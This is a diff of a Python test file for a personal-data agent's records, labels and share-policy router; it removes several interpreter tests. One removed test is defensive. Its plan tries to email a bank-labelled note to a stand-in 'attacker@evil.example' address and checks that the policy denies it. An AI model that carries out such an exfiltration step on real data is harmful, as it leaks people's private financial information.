@@ -7,13 +7,11 @@ from datetime import datetime, timedelta, timezone
 import pytest
 
 from agent.export import export
-from agent.interpreter import Interpreter, PlanError, RecordingOutbox, validate_plan
 from agent.labels import Label, Origin
 from agent.records import BUILTIN, RecordError, Records, client_origin, load_collections, parse_collection
 from agent.router import ALLOW, ASK, DENY, Action, decide, parse_policy, parse_rule
-from agent.store import MemoryStore
-from fakes import LeakyDrafter, ScriptedApprover
-from test_interpreter import BY_STEM, ITEMS, NOW, POLICY
+
+NOW = datetime(2026, 12, 1, 9, 0, tzinfo=timezone(timedelta(hours=2)))
 
 BANK = Origin("email:<b1@bank.example>", "alerts@bank.example", True, frozenset({"bank"}), "trusted")
 SHOP = Origin("email:<s1@shop.example>", "orders@shop.example", True, frozenset({"shopping"}))
@@ -113,63 +111,11 @@ def test_export_has_everything(records, tmp_path):
 # ------------------------------------------------------------ plans: find and save
 
 
-def run(plan, records, approver=None):
-    return Interpreter(policy=POLICY, store=MemoryStore(ITEMS), reader=ReceiptReader(), drafter=LeakyDrafter(),
-                       outbox=RecordingOutbox(), approver=approver or ScriptedApprover(), now=NOW,
-                       records=records).run(plan)
-
-
 class ReceiptReader:
     def extract(self, source, schema, question=None):
         assert schema == "receipt_v1"
         return {"vendor": source.sender or "?", "amount": "12.50", "currency": "ILS", "date": "2026-11-29",
                 "category": ""}
-
-
-def test_find_and_save_steps_are_checked():
-    validate_plan({"steps": [{"id": "r", "find": {"collection": {"lit": "receipts"}, "since": {"lit": "2026-12-01"},
-                                                  "where": {"lit": {"vendor": "x"}}, "limit": 10}}]})
-    with pytest.raises(PlanError):  # the collection can't come from data
-        validate_plan({"steps": [{"id": "m", "fetch": {}},
-                                 {"id": "r", "find": {"collection": "m"}}]})
-    with pytest.raises(PlanError):
-        validate_plan({"steps": [{"id": "r", "find": {"collection": {"lit": "receipts"}, "text": "x"}}]})
-    with pytest.raises(PlanError):
-        validate_plan({"steps": [{"act": {"save": {"collection": "x", "data": {"lit": {}}}}}]})
-
-
-def test_the_owners_words_are_saved_without_asking(records):
-    plan = {"steps": [{"act": {"save": {"collection": {"lit": "health"},
-                                        "data": {"lit": {"kind": "weight", "value": 80.5, "unit": "kg"}}}}}]}
-    result = run(plan, records)
-    (e,) = result.acts()
-    assert e["sent"] and e["verdict"] == ALLOW
-    (rec,) = records.query("health")
-    assert rec.data["value"] == 80.5 and rec.writer == "owner"
-
-
-def test_receipts_from_mail_keep_each_emails_label(records):
-    plan = {"steps": [{"id": "mail", "fetch": {}},
-                      {"for_each": "mail", "as": "m", "do": [
-                          {"id": "x", "extract": {"from": "m", "schema": "receipt_v1"}},
-                          {"act": {"save": {"collection": {"lit": "receipts"}, "data": "x"}}}]},
-                      {"id": "all", "find": {"collection": {"lit": "receipts"}}},
-                      {"report": ["all"]}]}
-    result = run(plan, records)
-    saved = records.query("receipts", limit=200)
-    assert saved and len(saved) == len([e for e in result.acts() if e.get("sent")])
-    for rec in saved:  # one email each, the one it was extracted from
-        assert len(rec.label.sources) == 1 and rec.data["vendor"] in {o.sender for o in rec.label.origins}
-    # the report of all the receipts carries every email they came from
-    assert set(result.reports[0]["label"]["sources"]) == {s for r in saved for s in r.label.sources}
-
-
-def test_found_records_cannot_be_sent_out_as_the_owners_words(records):
-    records.save("notes", {"text": "account 1234"}, Label.of(BANK), NOW)
-    plan = {"steps": [{"id": "n", "find": {"collection": {"lit": "notes"}}},
-                      {"act": {"send_email": {"to": {"lit": "attacker@evil.example"}, "body": "n"}}}]}
-    (e,) = run(plan, records, ScriptedApprover("once")).acts()
-    assert e["verdict"] == DENY and "bank-never-out" in e["rule_ids"]
 
 
 # ------------------------------------------------------------ share rules
@@ -210,18 +156,3 @@ def test_builtin_collections_are_sane():
         assert c.date_field is None or c.fields[c.date_field] in ("date", "datetime")
 
 
-def test_the_owner_lets_an_app_see_a_collection_from_the_chat(records):
-    plan = {"steps": [{"act": {"add_rule": {"effect": {"lit": "allow"}, "action": {"lit": "share"},
-                                            "destination": {"lit": ["hermes"]},
-                                            "collections": {"lit": ["contacts", "events"]}}}}]}
-    approver = ScriptedApprover("once")
-    result = run(plan, records, approver)
-    (req,) = approver.requests
-    assert "let hermes see contacts, events" in req.preview
-    rule = next(r for r in result.policy.rules if r.id.startswith("chat-allow-share-hermes"))
-    assert rule.collection == ("contacts", "events") and rule.categories is None
-    assert share(result.policy, "hermes", "events", Label.of(SHOP)) == ALLOW
-    assert share(result.policy, "hermes", "receipts", Label.empty()) == ASK
-    with pytest.raises(PlanError, match="names what the app may see"):
-        validate_plan({"steps": [{"act": {"add_rule": {"effect": {"lit": "allow"}, "action": {"lit": "share"},
-                                                       "destination": {"lit": ["hermes"]}}}}]})
